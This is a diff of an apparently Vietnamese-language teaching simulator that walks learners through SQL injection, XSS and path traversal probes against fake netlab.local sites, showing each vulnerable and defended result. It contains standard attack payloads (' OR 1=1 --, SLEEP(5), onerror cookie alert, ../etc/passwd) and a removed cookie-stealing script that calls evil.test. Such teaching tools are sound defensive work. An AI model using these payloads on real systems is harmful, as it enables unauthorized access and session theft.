@@ -199,99 +199,284 @@
     }
 
     // =========================================================================
-    // 2. OWASP TOP 10 SIMULATOR (SQLi / XSS / LFI + Defense & WAF Logs)
+    // 2. OWASP TOP 10 SIMULATOR (Red-Team Black-Box Recon + Mini-Browser + Blue-Team Log)
     // =========================================================================
     function mountOwasp(container) {
         const MODES = {
             sqli: {
                 label: '💉 SQL Injection',
-                preset: "' OR 1=1 --",
+                urlBase: 'https://shop.netlab.local/login',
+                steps: [
+                    { id: 's1', name: '1. Dò lỗi dấu nháy (\')', payload: "admin'", signal: 'Gửi 1 dấu nháy đơn → nếu trang báo HTTP 500 hoặc lộ "SQL syntax error", gần như chắc chắn đầu vào đang bị nối thẳng vào câu SQL.' },
+                    { id: 's2', name: '2. Dò Time-based (SLEEP)', payload: "' AND SLEEP(5) --", signal: 'Khi web tắt thông báo lỗi (Blind SQLi), pentester thử SLEEP(5): nếu Response Time nhảy từ ~40ms lên ~5020ms ⇒ DB đã thực thi lệnh!' },
+                    { id: 's3', name: '3. PoC Bypass Login', payload: "' OR 1=1 --", signal: 'Biến mệnh đề WHERE thành luôn đúng (TRUE) → trình duyệt tự động đăng nhập vào tài khoản đầu tiên (Admin) mà không cần mật khẩu.' }
+                ],
                 defenseName: 'Prepared Statements (Parameterized Query)',
                 build(payload, safe) {
+                    const isQuoteErr = /^[^']*'$/.test(payload.trim());
+                    const isSleep = /sleep\s*\(/i.test(payload);
+                    const isBypass = /('|--|\bor\b\s+1\s*=\s*1|union|select)/i.test(payload) && !isQuoteErr && !isSleep;
+                    const isAtk = isQuoteErr || isSleep || isBypass;
+
+                    let status = '200 OK', statusCls = 'ok', ms = 38;
+                    let browserHtml = '';
+                    let attackerNote = 'Đầu vào bình thường — không có dấu hiệu bất thường trong phản hồi.';
+
+                    if (safe) {
+                        status = isAtk ? '401 Unauthorized' : '401 Unauthorized';
+                        statusCls = 'warn';
+                        ms = 34;
+                        browserHtml = `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 space-y-2">
+                            <div class="text-xs font-bold text-slate-200">🛒 ShopNetLab — Đăng nhập</div>
+                            <div class="text-xs px-2.5 py-1.5 rounded bg-slate-800 text-amber-300 border border-amber-500/30">Sai tên đăng nhập hoặc mật khẩu.</div>
+                            <div class="text-[11px] text-slate-400">Không lộ lỗi SQL, không bị trễ thời gian, không bypass được.</div>
+                        </div>`;
+                        attackerNote = isAtk
+                            ? '🛡️ Đã vá bằng Prepared Statement: ký tự đặc biệt chỉ được coi là chuỗi dữ liệu thuần → Attacker không thấy lỗi SQL, không trễ SLEEP, không thể khai thác.'
+                            : attackerNote;
+                    } else if (isQuoteErr) {
+                        status = '500 Internal Server Error';
+                        statusCls = 'bad';
+                        ms = 49;
+                        browserHtml = `<div class="p-3 rounded-lg bg-rose-950/40 border border-rose-500/50 space-y-1.5 font-mono text-[11.5px]">
+                            <div class="text-rose-300 font-bold">⚠️ Fatal error: Uncaught mysqli_sql_exception</div>
+                            <div class="text-rose-200">You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near <b>''' AND pass = '123''</b> at line 1</div>
+                            <div class="text-slate-400">in /var/www/shop/api/login.php on line 24</div>
+                        </div>`;
+                        attackerNote = '🎯 DẤU HIỆU LỘ LỖI (Error-based): Chỉ cần thêm 1 dấu nháy đơn (\') mà trang vỡ HTTP 500 + lộ tên DBMS (MySQL) ⇒ xác nhận dính SQL Injection!';
+                    } else if (isSleep) {
+                        status = '200 OK (Delayed!)';
+                        statusCls = 'bad';
+                        ms = 5024;
+                        browserHtml = `<div class="p-3 rounded-lg bg-amber-950/30 border border-amber-500/50 space-y-1.5">
+                            <div class="text-xs font-bold text-amber-300">⏱️ Trang web phản hồi chậm bất thường: 5.024 ms!</div>
+                            <div class="text-xs text-slate-300">Sai tên đăng nhập hoặc mật khẩu.</div>
+                        </div>`;
+                        attackerNote = '🎯 DẤU HIỆU THỜI GIAN (Time-based Blind): Dù giao diện không in lỗi SQL, thời gian phản hồi tăng đúng 5 giây khớp lệnh SLEEP(5) ⇒ xác nhận dính Blind SQLi!';
+                    } else if (isBypass) {
+                        status = '200 OK (Logged in!)';
+                        statusCls = 'bad';
+                        ms = 44;
+                        browserHtml = `<div class="p-3 rounded-lg bg-rose-950/35 border border-rose-500/50 space-y-1.5">
+                            <div class="flex items-center justify-between"><span class="text-xs font-bold text-rose-300">🚨 ShopNetLab — ADMIN DASHBOARD</span><span class="text-[10px] font-mono px-1.5 py-0.5 rounded bg-rose-500/25 text-rose-200">role: SUPERADMIN</span></div>
+                            <div class="text-xs text-slate-200">Xin chào, <b>admin</b>! Tổng doanh thu: <b>4.280.000.000đ</b> · Danh sách 12.400 khách hàng...</div>
+                        </div>`;
+                        attackerNote = '🚨 KHAI THÁC THÀNH CÔNG: Đăng nhập thẳng vào tài khoản Admin đầu tiên trong bảng users mà không cần mật khẩu.';
+                    } else {
+                        browserHtml = `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 text-xs text-slate-300">🛒 ShopNetLab — Sai tên đăng nhập hoặc mật khẩu.</div>`;
+                    }
+
                     const req = `POST /api/login HTTP/1.1\nHost: shop.netlab.local\nContent-Type: application/x-www-form-urlencoded\n\nusername=${payload}&password=123`;
-                    const isAtk = /('|--|\bor\b|union|select)/i.test(payload);
                     const backend = safe
-                        ? `// Prepared Statement (An toàn):\nSELECT id, role FROM users WHERE username = ? AND pass = ?\n  Bind[1] = "${payload}" (chỉ coi là chuỗi dữ liệu thuần)\n  → Kết quả: 0 rows (Đăng nhập thất bại — không thể phá vỡ cú pháp SQL!)`
-                        : `// Ghép chuỗi trực tiếp (LỖI NGHIÊM TRỌNG):\nSELECT id, role FROM users WHERE username = '${payload}' AND pass = '123'\n  → ${isAtk ? '🚨 BYPASS THÀNH CÔNG! Trả về row đầu tiên: { id: 1, username: "admin", role: "SUPERADMIN" }' : 'Thực thi truy vấn bình thường (0 rows).'}`;
-                    const log = `198.51.100.22 - - [18/Dec/2026:18:40:12 +0700] "POST /api/login HTTP/1.1" ${safe && isAtk ? '403' : '200'} 412\n` +
-                        (isAtk ? `[ModSecurity WAF] id "942100" SQL Injection Attack Detected via libinjection — Matched "${payload}" -> ${safe ? 'ACTION: BLOCKED (403)' : 'ACTION: DETECT-ONLY (LEAKED!)'}` : '[ModSecurity WAF] Clean request.');
-                    return { req, backend, log, compromised: isAtk && !safe };
+                        ? `// Prepared Statement (An toàn):\nSELECT id, role FROM users WHERE username = ? AND pass = ?\n  Bind[1] = "${payload}" → 0 rows`
+                        : `// Ghép chuỗi trực tiếp (LỖI):\nSELECT id, role FROM users WHERE username = '${payload}' AND pass = '123'`;
+                    const log = `198.51.100.22 - - "POST /api/login HTTP/1.1" ${status.split(' ')[0]} (${ms}ms)\n` +
+                        (isAtk ? `[ModSecurity WAF] id "942100" SQLi Detected — Matched "${payload}" -> ${safe ? 'BLOCKED' : 'DETECT-ONLY (LEAKED!)'}` : '[ModSecurity WAF] Clean request.');
+                    return { url: 'https://shop.netlab.local/login', status, statusCls, ms, browserHtml, attackerNote, req, backend, log, compromised: isAtk && !safe };
                 }
             },
             xss: {
                 label: '⚡ XSS (Cross-Site Scripting)',
-                preset: `<script>fetch('https://evil.test/?c='+document.cookie)</script>`,
+                urlBase: 'https://portal.netlab.local/search?q=',
+                steps: [
+                    { id: 'x1', name: '1. Dò phản xạ (Canary)', payload: 'netlab_probe_123', signal: 'Nhập chuỗi duy nhất rồi View Source (Ctrl+U) xem nó có xuất hiện lại trong HTML hay không và nằm ở vị trí nào.' },
+                    { id: 'x2', name: '2. Dò ký tự HTML (<b>)', payload: '<b>IN_DAM_TEST</b>', signal: 'Thử chèn thẻ HTML vô hại <b>...</b>: nếu chữ hiện IN ĐẬM trên web thay vì in nguyên văn "<b>..." ⇒ web KHÔNG mã hóa ký tự < >!' },
+                    { id: 'x3', name: '3. PoC chạy JavaScript', payload: `<img src=x onerror="alert('XSS: '+document.cookie)">`, signal: 'Chèn sự kiện JS (onerror / <script>) → trình duyệt thực thi mã độc ngay trong phiên của người xem.' }
+                ],
                 defenseName: 'HTML Output Encoding + HttpOnly Cookie + CSP',
                 build(payload, safe) {
+                    const isHtml = /<[a-z!/]/i.test(payload);
+                    const isJs = /(<script|onerror|onload|javascript:)/i.test(payload);
+                    const isAtk = isHtml || isJs;
+                    let status = '200 OK', statusCls = 'ok', ms = 29;
+                    let browserHtml = '';
+                    let attackerNote = '🔍 Bước dò phản xạ: chuỗi xuất hiện lại trong HTML tại <p>Kết quả cho: ... </p> → có thể thử tiếp thẻ HTML.';
+
+                    if (safe) {
+                        status = isJs ? '200 OK (Encoded)' : '200 OK';
+                        browserHtml = `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 space-y-1.5 text-xs">
+                            <div class="font-bold text-slate-200">🔎 Portal Search</div>
+                            <div class="text-slate-300">Kết quả tìm kiếm cho: <code class="text-emerald-300">${esc(payload)}</code></div>
+                            <div class="text-[11px] text-slate-400">View Source: <code>&amp;lt;...&amp;gt;</code> (Đã encode an toàn, không thực thi thẻ HTML/JS).</div>
+                        </div>`;
+                        attackerNote = isAtk
+                            ? '🛡️ Đã vá: Trình duyệt in nguyên văn ký tự < > (đã chuyển thành &lt; &gt;), không render thẻ HTML và không chạy được JS.'
+                            : attackerNote;
+                    } else if (isJs) {
+                        status = '200 OK (JS Executed!)';
+                        statusCls = 'bad';
+                        browserHtml = `<div class="p-3 rounded-lg bg-rose-950/35 border border-rose-500/50 space-y-2">
+                            <div class="text-xs font-bold text-slate-200">🔎 Portal Search</div>
+                            <div class="rounded-lg bg-slate-950 border border-amber-400/70 p-2.5 shadow-lg space-y-1">
+                                <div class="text-[11px] font-bold text-amber-300">💬 Browser Alert Popup (JavaScript Executed!)</div>
+                                <div class="text-xs font-mono text-rose-200">XSS: session=eyJhbGciOiJIUzI1NiJ9.admin_token</div>
+                            </div>
+                        </div>`;
+                        attackerNote = '🚨 KHAI THÁC THÀNH CÔNG: Mã JavaScript chạy trực tiếp trong trình duyệt nạn nhân và đọc được document.cookie (vì thiếu HttpOnly + thiếu Output Encoding).';
+                    } else if (isHtml) {
+                        status = '200 OK (HTML Injected!)';
+                        statusCls = 'bad';
+                        browserHtml = `<div class="p-3 rounded-lg bg-amber-950/30 border border-amber-500/50 space-y-1.5 text-xs">
+                            <div class="font-bold text-slate-200">🔎 Portal Search</div>
+                            <div class="text-slate-200">Kết quả tìm kiếm cho: <b class="text-amber-300 underline">IN_DAM_TEST</b></div>
+                            <div class="text-[11px] font-mono text-amber-200">View Source: &lt;p&gt;Kết quả cho: &lt;b&gt;IN_DAM_TEST&lt;/b&gt;&lt;/p&gt;</div>
+                        </div>`;
+                        attackerNote = '🎯 DẤU HIỆU NHẬN BIẾT: Thẻ <b> được trình duyệt render thành chữ in đậm thật (không bị escape thành &lt;b&gt;) ⇒ web chắc chắn dính HTML Injection / XSS!';
+                    } else {
+                        browserHtml = `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 space-y-1 text-xs">
+                            <div class="font-bold text-slate-200">🔎 Portal Search</div>
+                            <div class="text-slate-300">Kết quả tìm kiếm cho: <span class="text-cyan-300">${esc(payload)}</span></div>
+                            <div class="text-[11px] font-mono text-slate-400">View Source: &lt;p&gt;Kết quả cho: ${esc(payload)}&lt;/p&gt; ← phản xạ trực tiếp!</div>
+                        </div>`;
+                    }
+
                     const req = `GET /search?q=${encodeURIComponent(payload)} HTTP/1.1\nHost: portal.netlab.local\nCookie: session=eyJhbGci...`;
-                    const isAtk = /(<script|onerror|onload|javascript:)/i.test(payload);
                     const backend = safe
-                        ? `// Output Encoded + CSP: script-src 'self' + Cookie HttpOnly:\n<p>Kết quả cho: ${esc(payload)}</p>\n  → Trình duyệt chỉ hiển thị chữ thuần, KHÔNG thực thi JS và JS không đọc được HttpOnly cookie!`
-                        : `// In thẳng vào DOM (LỖI NGHIÊM TRỌNG):\n<p>Kết quả cho: ${payload}</p>\n  → ${isAtk ? '🚨 SCRIPT THỰC THI TRONG TRÌNH DUYỆT NẠN NHÂN! Đánh cắp Cookie phiên đăng nhập gửi về https://evil.test/' : 'Hiển thị chuỗi bình thường.'}`;
-                    const log = `198.51.100.35 - - [18/Dec/2026:18:41:03 +0700] "GET /search?q=${encodeURIComponent(payload)} HTTP/1.1" ${safe && isAtk ? '403' : '200'} 1820\n` +
-                        (isAtk ? `[ModSecurity WAF] id "941100" XSS Attack Detected via libinjection -> ${safe ? 'ACTION: BLOCKED (403)' : 'ACTION: BYPASSED (COOKIE STOLEN!)'}` : '[ModSecurity WAF] Clean request.');
-                    return { req, backend, log, compromised: isAtk && !safe };
+                        ? `// Output Encoded + HttpOnly + CSP:\n<p>Kết quả cho: ${esc(payload)}</p>`
+                        : `// In thẳng vào HTML (LỖI):\n<p>Kết quả cho: ${payload}</p>`;
+                    const log = `198.51.100.35 - - "GET /search?q=${encodeURIComponent(payload)} HTTP/1.1" 200\n` +
+                        (isJs ? `[ModSecurity WAF] id "941100" XSS Detected -> ${safe ? 'BLOCKED' : 'BYPASSED!'}` : '[ModSecurity WAF] No XSS rule triggered.');
+                    return { url: `https://portal.netlab.local/search?q=${payload}`, status, statusCls, ms, browserHtml, attackerNote, req, backend, log, compromised: isAtk && !safe };
                 }
             },
             lfi: {
                 label: '📂 LFI / Path Traversal',
-                preset: '../../../../etc/passwd',
-                defenseName: 'Strict Allowlist + chroot / basename()',
+                urlBase: 'https://docs.netlab.local/view?file=',
+                steps: [
+                    { id: 'f1', name: '1. Quan sát URL (?file=...)', payload: 'guide.pdf', signal: 'Recon bề mặt tấn công: thấy tham số truyền tên file trực tiếp (?file=, ?page=, ?doc=) → mục tiêu nghi vấn hàng đầu cho LFI/Path Traversal.' },
+                    { id: 'f2', name: '2. Dò tên file không tồn tại', payload: 'khong_ton_tai_xyz', signal: 'Nhập tên file rác để xem server có lộ đường dẫn thư mục thật (/var/www/uploads/...) hay không.' },
+                    { id: 'f3', name: '3. PoC leo thư mục (../)', payload: '../../../../etc/passwd', signal: 'Dùng chuỗi ../ thoát khỏi thư mục uploads để đọc file cấu hình hệ thống /etc/passwd.' }
+                ],
+                defenseName: 'Strict Allowlist + basename()',
                 build(payload, safe) {
-                    const req = `GET /download?file=${payload} HTTP/1.1\nHost: docs.netlab.local`;
-                    const isAtk = /(\.\.\/|\.\.\\|\/etc\/passwd|win\.ini)/i.test(payload);
+                    const isDotDot = /(\.\.\/|\.\.\\|\/etc\/passwd|win\.ini)/i.test(payload);
+                    const isProbeBad = payload.trim() !== 'guide.pdf' && !isDotDot;
+                    let status = '200 OK', statusCls = 'ok', ms = 31;
+                    let browserHtml = '';
+                    let attackerNote = '👀 Recon: Tham số ?file=guide.pdf rất có thể được ghép trực tiếp vào hàm mở file trên server. Hãy thử bước 2!';
+
+                    if (safe) {
+                        status = payload.trim() === 'guide.pdf' ? '200 OK' : '400 Bad Request';
+                        statusCls = payload.trim() === 'guide.pdf' ? 'ok' : 'warn';
+                        browserHtml = payload.trim() === 'guide.pdf'
+                            ? `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 text-xs text-slate-200">📄 Đang hiển thị tài liệu hợp lệ: <b>guide.pdf</b></div>`
+                            : `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 text-xs text-amber-300">400 Bad Request — Tài liệu không nằm trong danh sách cho phép (Allowlist).</div>`;
+                        attackerNote = payload.trim() !== 'guide.pdf'
+                            ? '🛡️ Đã vá bằng Allowlist: mọi đường dẫn lạ hoặc ../ đều bị chặn ngay, không lộ đường dẫn thật của server.'
+                            : attackerNote;
+                    } else if (isDotDot) {
+                        status = '200 OK (File Leaked!)';
+                        statusCls = 'bad';
+                        browserHtml = `<div class="p-3 rounded-lg bg-rose-950/35 border border-rose-500/50 font-mono text-[11px] text-rose-200 space-y-0.5">
+                            <div class="font-bold text-rose-300 mb-1">🚨 Nội dung file /etc/passwd hiển thị ngay trên trình duyệt:</div>
+                            <div>root:x:0:0:root:/root:/bin/bash</div>
+                            <div>daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin</div>
+                            <div>www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin</div>
+                            <div>deploy:x:1000:1000:Deploy User:/home/deploy:/bin/bash</div>
+                        </div>`;
+                        attackerNote = '🚨 KHAI THÁC THÀNH CÔNG: Đọc được toàn bộ danh sách user hệ thống (/etc/passwd), từ đó có thể đọc tiếp .env, SSH key hoặc log để leo lên RCE!';
+                    } else if (isProbeBad) {
+                        status = '500 Internal Server Error';
+                        statusCls = 'bad';
+                        browserHtml = `<div class="p-3 rounded-lg bg-amber-950/35 border border-amber-500/50 font-mono text-[11px] text-amber-200">
+                            ⚠️ Warning: file_get_contents(/var/www/html/uploads/${esc(payload)}): Failed to open stream: No such file or directory
+                        </div>`;
+                        attackerNote = '🎯 DẤU HIỆU NHẬN BIẾT: Lỗi trả về lộ nguyên đường dẫn tuyệt đối Linux (/var/www/html/uploads/ = sâu 4 cấp) ⇒ Attacker biết chính xác cần dùng 4 lần ../ để về gốc /!';
+                    } else {
+                        browserHtml = `<div class="p-3 rounded-lg bg-slate-900 border border-slate-700 text-xs text-slate-200">📄 <b>Docs Portal</b> — Đang xem: <code class="text-cyan-300">guide.pdf</code> (Hướng dẫn sử dụng nội bộ...)</div>`;
+                    }
+
+                    const req = `GET /view?file=${payload} HTTP/1.1\nHost: docs.netlab.local`;
                     const backend = safe
-                        ? `// Kiểm tra Allowlist (An toàn):\nconst ALLOWED = { guide: 'guide.pdf', policy: 'policy.pdf' };\nif (!ALLOWED[file]) return 400 Bad Request;\n  → Chặn hoàn toàn đường dẫn "${payload}"!`
-                        : `// Nối đường dẫn trực tiếp (LỖI NGHIÊM TRỌNG):\nfs.readFile('/var/www/uploads/' + '${payload}')\n  → ${isAtk ? '🚨 ĐỌC TRÁI PHÉP FILE HỆ THỐNG:\nroot:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin' : 'Đọc file trong thư mục uploads.'}`;
-                    const log = `198.51.100.49 - - [18/Dec/2026:18:42:19 +0700] "GET /download?file=${payload} HTTP/1.1" ${safe && isAtk ? '403' : '200'} ${isAtk && !safe ? '2418' : '128'}\n` +
-                        (isAtk ? `[ModSecurity WAF] id "930100" Path Traversal Attack (/../) -> ${safe ? 'ACTION: BLOCKED (403)' : 'ACTION: FILE LEAKED (/etc/passwd)!'}` : '[ModSecurity WAF] Clean request.');
-                    return { req, backend, log, compromised: isAtk && !safe };
+                        ? `// Allowlist (An toàn):\nconst ALLOWED = { 'guide.pdf': '/safe/guide.pdf' };\nif (!ALLOWED[file]) return 400;`
+                        : `// Nối đường dẫn trực tiếp (LỖI):\nfile_get_contents('/var/www/html/uploads/' . '${payload}')`;
+                    const log = `198.51.100.49 - - "GET /view?file=${payload} HTTP/1.1" ${status.split(' ')[0]}\n` +
+                        (isDotDot ? `[ModSecurity WAF] id "930100" Path Traversal (/../) -> ${safe ? 'BLOCKED' : 'FILE LEAKED!'}` : '[ModSecurity WAF] No traversal alert.');
+                    return { url: `https://docs.netlab.local/view?file=${payload}`, status, statusCls, ms, browserHtml, attackerNote, req, backend, log, compromised: (isDotDot || isProbeBad) && !safe };
                 }
             }
         };
 
-        const state = { mode: 'sqli', payload: MODES.sqli.preset, safe: false };
+        const state = { mode: 'sqli', stepIdx: 0, payload: MODES.sqli.steps[0].payload, safe: false };
 
         function render() {
             const m = MODES[state.mode];
             const out = m.build(state.payload, state.safe);
+            const stBadge = out.statusCls === 'bad'
+                ? 'bg-rose-500/20 text-rose-300 border-rose-500/50'
+                : out.statusCls === 'warn'
+                    ? 'bg-amber-500/20 text-amber-300 border-amber-500/45'
+                    : 'bg-emerald-500/20 text-emerald-300 border-emerald-500/45';
+
             container.innerHTML = `
             <div class="rounded-2xl border border-violet-500/35 bg-slate-950/80 p-4 space-y-3">
                 <div class="flex flex-wrap items-center justify-between gap-2">
                     <div>
-                        <div class="text-xs font-mono uppercase tracking-wider text-violet-300 font-bold">🧪 Interactive Sandbox · OWASP Top 10 (Request → Backend → WAF Log)</div>
-                        <div class="text-xs text-slate-400">Thử thay đổi payload tấn công và bật/tắt cơ chế phòng thủ để thấy sự khác biệt ở tầng Backend và Nginx/WAF Log.</div>
+                        <div class="text-xs font-mono uppercase tracking-wider text-violet-300 font-bold">🧪 Interactive Lab · Góc nhìn Attacker (Trình duyệt thực tế) ↔ Blue Team</div>
+                        <div class="text-xs text-slate-400">Đi theo 3 bước dò thực tế của Pentester để thấy dấu hiệu lộ lỗi trên trình duyệt, sau đó đối chiếu với tầng Backend &amp; WAF Log.</div>
                     </div>
                     <button type="button" class="text-xs py-1 px-3 rounded-lg font-bold border ${state.safe ? 'bg-emerald-500/20 text-emerald-300 border-emerald-500/50' : 'bg-rose-500/15 text-rose-300 border-rose-500/45'}" data-ow-act="toggle-safe">
                         ${state.safe ? '🛡️ Trạng thái: ĐÃ VÁ (' + m.defenseName.split(' ')[0] + ')' : '⚠️ Trạng thái: CHƯA VÁ (Vulnerable)'}
                     </button>
                 </div>
 
+                <!-- Vulnerability tabs -->
                 <div class="flex flex-wrap gap-1.5">
                     ${Object.entries(MODES).map(([k, v]) => `<button type="button" class="ddos-sc-btn ${state.mode === k ? 'active' : ''}" data-ow-mode="${k}">${v.label}</button>`).join('')}
                 </div>
 
+                <!-- Real-world Black-box Probing Steps -->
+                <div class="space-y-1.5">
+                    <div class="text-[11px] font-mono uppercase text-rose-300 font-bold">🔴 Quy trình dò nhận biết ngoài thực tế (bấm từng bước):</div>
+                    <div class="flex flex-wrap gap-1.5">
+                        ${m.steps.map((s, idx) => `<button type="button" class="text-xs px-2.5 py-1.5 rounded-lg border font-semibold transition-all ${state.stepIdx === idx ? 'bg-rose-500/20 text-rose-200 border-rose-400/70' : 'bg-slate-900 text-slate-300 border-slate-800 hover:border-slate-600'}" data-ow-step="${idx}">${esc(s.name)}</button>`).join('')}
+                    </div>
+                </div>
+
+                <!-- Editable payload input -->
                 <div class="flex flex-wrap items-center gap-2">
-                    <label class="text-xs font-semibold text-slate-300">Payload:</label>
+                    <label class="text-xs font-semibold text-slate-300">Input / Payload:</label>
                     <input id="ow-payload-in" type="text" value="${esc(state.payload)}" class="flex-1 min-w-[220px] bg-slate-900 border border-slate-700 rounded-lg px-2.5 py-1.5 text-xs font-mono text-amber-200 focus:outline-none focus:border-cyan-400" />
-                    <button type="button" class="btn-secondary text-[11px] py-1 px-2.5" data-ow-act="reset">⚡ Nạp payload mẫu</button>
                 </div>
 
-                <div class="grid grid-cols-1 lg:grid-cols-2 gap-3">
-                    <div class="rounded-xl border border-slate-800 bg-[#070d19] p-3 space-y-1">
-                        <div class="text-[11px] font-mono uppercase text-cyan-400 font-bold">1. HTTP Request gửi lên Server</div>
-                        <pre class="text-[11.5px] font-mono text-slate-200 whitespace-pre-wrap break-all">${esc(out.req)}</pre>
+                <!-- REALISTIC MINI-BROWSER (What Attacker / User ACTUALLY sees) -->
+                <div class="rounded-xl border border-slate-700/80 bg-[#0b1222] overflow-hidden">
+                    <div class="flex flex-wrap items-center gap-2 px-3 py-2 bg-slate-900 border-b border-slate-800">
+                        <div class="flex items-center gap-1.5 shrink-0">
+                            <span class="w-2.5 h-2.5 rounded-full bg-rose-500/80"></span>
+                            <span class="w-2.5 h-2.5 rounded-full bg-amber-400/80"></span>
+                            <span class="w-2.5 h-2.5 rounded-full bg-emerald-400/80"></span>
+                        </div>
+                        <div class="flex-1 min-w-[180px] px-2.5 py-1 rounded-md bg-slate-950 border border-slate-800 font-mono text-[11px] text-slate-300 truncate">🔒 ${esc(out.url)}</div>
+                        <span class="text-[11px] font-mono font-bold px-2 py-0.5 rounded border ${stBadge}">${esc(out.status)}</span>
+                        <span class="text-[11px] font-mono ${out.ms > 2000 ? 'text-amber-300 font-bold' : 'text-slate-400'}">⏱ ${out.ms} ms</span>
                     </div>
-                    <div class="rounded-xl border ${out.compromised ? 'border-rose-500/50 bg-rose-950/20' : 'border-emerald-500/40 bg-emerald-950/15'} p-3 space-y-1">
-                        <div class="text-[11px] font-mono uppercase ${out.compromised ? 'text-rose-300' : 'text-emerald-300'} font-bold">2. Xử lý tại Backend (${state.safe ? esc(m.defenseName) : 'Code dính lỗ hổng'})</div>
-                        <pre class="text-[11.5px] font-mono text-slate-100 whitespace-pre-wrap break-all">${esc(out.backend)}</pre>
+                    <div class="p-3 space-y-2.5">
+                        ${out.browserHtml}
+                        <div class="text-xs rounded-lg px-3 py-2 border ${out.compromised ? 'bg-rose-950/30 border-rose-500/40 text-rose-100' : 'bg-slate-900/80 border-slate-800 text-slate-300'}">
+                            ${esc(out.attackerNote)}
+                        </div>
                     </div>
                 </div>
 
-                <div class="rounded-xl border border-slate-800 bg-[#060b14] p-3 space-y-1">
-                    <div class="text-[11px] font-mono uppercase text-amber-300 font-bold">3. Nginx Access Log &amp; ModSecurity WAF Alert</div>
-                    <pre class="text-[11.5px] font-mono text-emerald-300 whitespace-pre-wrap break-all">${esc(out.log)}</pre>
-                </div>
+                <!-- Blue Team Side-by-Side (Backend + WAF Log) -->
+                <details class="rounded-xl border border-slate-800 bg-slate-900/40 p-3" open>
+                    <summary class="cursor-pointer text-xs font-bold text-cyan-300 select-none">🔵 Góc nhìn Blue Team: HTTP Request, Backend Code &amp; ModSecurity WAF Log</summary>
+                    <div class="grid grid-cols-1 lg:grid-cols-2 gap-2.5 mt-2.5">
+                        <div class="rounded-lg border border-slate-800 bg-[#070d19] p-2.5 space-y-1">
+                            <div class="text-[10.5px] font-mono uppercase text-cyan-400 font-bold">HTTP Request</div>
+                            <pre class="text-[11px] font-mono text-slate-200 whitespace-pre-wrap break-all">${esc(out.req)}</pre>
+                        </div>
+                        <div class="rounded-lg border ${out.compromised ? 'border-rose-500/40 bg-rose-950/15' : 'border-emerald-500/35 bg-emerald-950/10'} p-2.5 space-y-1">
+                            <div class="text-[10.5px] font-mono uppercase ${out.compromised ? 'text-rose-300' : 'text-emerald-300'} font-bold">Backend (${state.safe ? esc(m.defenseName) : 'Code dính lỗi'})</div>
+                            <pre class="text-[11px] font-mono text-slate-100 whitespace-pre-wrap break-all">${esc(out.backend)}</pre>
+                        </div>
+                    </div>
+                    <div class="rounded-lg border border-slate-800 bg-[#060b14] p-2.5 mt-2.5 space-y-1">
+                        <div class="text-[10.5px] font-mono uppercase text-amber-300 font-bold">Nginx &amp; ModSecurity WAF Log</div>
+                        <pre class="text-[11px] font-mono text-emerald-300 whitespace-pre-wrap break-all">${esc(out.log)}</pre>
+                    </div>
+                </details>
             </div>`;
         }
 
@@ -299,17 +484,30 @@
             container.dataset.owBound = '1';
             container.addEventListener('click', (e) => {
                 const mBtn = e.target.closest('[data-ow-mode]');
-                if (mBtn) { state.mode = mBtn.dataset.owMode; state.payload = MODES[state.mode].preset; render(); return; }
+                if (mBtn) {
+                    state.mode = mBtn.dataset.owMode;
+                    state.stepIdx = 0;
+                    state.payload = MODES[state.mode].steps[0].payload;
+                    render();
+                    return;
+                }
+                const sBtn = e.target.closest('[data-ow-step]');
+                if (sBtn) {
+                    state.stepIdx = Number(sBtn.dataset.owStep);
+                    state.payload = MODES[state.mode].steps[state.stepIdx].payload;
+                    render();
+                    return;
+                }
                 const act = e.target.closest('[data-ow-act]');
-                if (act) {
-                    if (act.dataset.owAct === 'toggle-safe') state.safe = !state.safe;
-                    if (act.dataset.owAct === 'reset') state.payload = MODES[state.mode].preset;
+                if (act && act.dataset.owAct === 'toggle-safe') {
+                    state.safe = !state.safe;
                     render();
                 }
             });
             container.addEventListener('input', (e) => {
                 if (e.target && e.target.id === 'ow-payload-in') {
                     state.payload = e.target.value;
+                    state.stepIdx = -1;
                     render();
                     const inp = document.getElementById('ow-payload-in');
                     if (inp) { inp.focus(); inp.setSelectionRange(inp.value.length, inp.value.length); }
